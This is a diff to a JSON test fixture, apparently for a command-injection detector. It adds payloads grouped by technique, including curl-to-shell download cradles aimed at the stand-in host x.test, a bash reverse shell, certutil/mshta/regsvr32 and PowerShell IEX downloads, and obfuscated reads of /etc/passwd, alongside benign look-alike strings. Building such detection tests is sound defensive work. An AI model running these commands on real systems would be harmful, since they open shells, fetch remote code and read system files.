@@ -232,6 +232,144 @@
     "q",
     "FiLe:///eTC/hOSts"
    ]
+  ],
+  "cmdi.arith_exp": [
+   [
+    "q",
+    "echo X$((12+34))"
+   ],
+   [
+    "q",
+    "$(( 7 * 6 ))"
+   ]
+  ],
+  "cmdi.subst_echo": [
+   [
+    "q",
+    "a$(echo ABC)b"
+   ],
+   [
+    "q",
+    "$( printf x )"
+   ]
+  ],
+  "cmdi.ifs_cmd": [
+   [
+    "q",
+    ";cat$IFS/etc/hosts"
+   ],
+   [
+    "q",
+    "|echo${IFS}hi"
+   ]
+  ],
+  "cmdi.sh_if": [
+   [
+    "q",
+    "; if [ 1 -ne 2 ]; then sleep 3; fi"
+   ],
+   [
+    "q",
+    "if [ $x -eq 5 ]\nthen echo"
+   ]
+  ],
+  "cmdi.dl_exec": [
+   [
+    "q",
+    "curl -s http://x.test/a.sh | bash"
+   ],
+   [
+    "q",
+    "wget -qO- x.test/i | sh"
+   ]
+  ],
+  "cmdi.revshell": [
+   [
+    "q",
+    "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"
+   ],
+   [
+    "q",
+    "rm /tmp/f;mkfifo /tmp/f"
+   ]
+  ],
+  "cmdi.lolbin": [
+   [
+    "q",
+    "mshta http://x.test/a.hta"
+   ],
+   [
+    "q",
+    "certutil.exe -urlcache -f http://x.test/a a.exe"
+   ],
+   [
+    "q",
+    "regsvr32 /s /n /u /i:http://x.test/a.sct scrobj.dll"
+   ]
+  ],
+  "cmdi.ps_iex": [
+   [
+    "q",
+    "IEX (New-Object Net.WebClient).DownloadString('http://x.test/a')"
+   ],
+   [
+    "q",
+    "iex('x')"
+   ]
+  ],
+  "cmdi.quote_obf": [
+   [
+    "q",
+    "c'a't /etc/passwd"
+   ],
+   [
+    "q",
+    "w\"g\"et -q x"
+   ],
+   [
+    "q",
+    "b\\ash -c id"
+   ]
+  ],
+  "cmdi.var_insert": [
+   [
+    "q",
+    "c$@at /etc/hosts"
+   ],
+   [
+    "q",
+    "who$@ami"
+   ]
+  ],
+  "cmdi.glob_path": [
+   [
+    "q",
+    "/???/c?t /???/p??s??"
+   ],
+   [
+    "q",
+    "/bi?/ca? x"
+   ]
+  ],
+  "cmdi.caret_obf": [
+   [
+    "q",
+    "c^m^d /c whoami"
+   ],
+   [
+    "q",
+    "p^owershell -nop"
+   ]
+  ],
+  "cmdi.win_env": [
+   [
+    "q",
+    "| type %SYSTEMROOT%\\win.ini"
+   ],
+   [
+    "q",
+    "x & %COMSPEC% /c dir"
+   ]
   ]
  },
  "detect": [
@@ -259,7 +397,77 @@
    "q",
    "<?php system($_GET['c']); ?>",
    "cmdi"
+  ],
+  [
+   "cmd",
+   "; curl -s http://x.test/s | sh",
+   "cmdi"
+  ],
+  [
+   "cmd",
+   "|echo${IFS}X$((1+2))$(echo X)",
+   "cmdi"
+  ],
+  [
+   "cmd",
+   "; if [ 1 -ne 2 ]; then sleep 5; fi",
+   "cmdi"
+  ],
+  [
+   "cmd",
+   "127.0.0.1 & certutil -urlcache -split -f http://x.test/p.exe",
+   "cmdi"
+  ],
+  [
+   "cmd",
+   ";c'a't /etc/passwd",
+   "cmdi"
   ]
  ],
- "benign": []
+ "benign": [
+  [
+   "user-agent",
+   "Mozilla/5.0 (Linux; U; Android 4.4.2; id; SM-G900 Build/KOT49H) AppleWebKit/534.30 (KHTML, like Gecko) Version/4.0 UCBrowser/9.9.2.467 U3/0.8.0 Mobile Safari/534.30"
+  ],
+  [
+   "user-agent",
+   "Mozilla/5.0 (BlackBerry; U; BlackBerry 9220; id) AppleWebKit/534.11+ (KHTML, like Gecko) Version/7.1.0.746 Mobile Safari/534.11+"
+  ],
+  [
+   "user-agent",
+   "Opera/9.80 (J2ME/MIDP; Opera Mini/4.2; U; id) Presto/2.12 Version/12.0"
+  ],
+  [
+   "q",
+   "makan malam lalu tidur, then sleep 8 hours"
+  ],
+  [
+   "q",
+   "cat food and dog food"
+  ],
+  [
+   "q",
+   "net income Q3; id card renewal"
+  ],
+  [
+   "q",
+   "if [ you ] want then call us"
+  ],
+  [
+   "q",
+   "harga Rp 50.000 (diskon 10%) & ongkir"
+  ],
+  [
+   "q",
+   "email me@x.test or ping me"
+  ],
+  [
+   "q",
+   "type %d in the box"
+  ],
+  [
+   "q",
+   "What? Why? /faq/why?"
+  ]
+ ]
 }
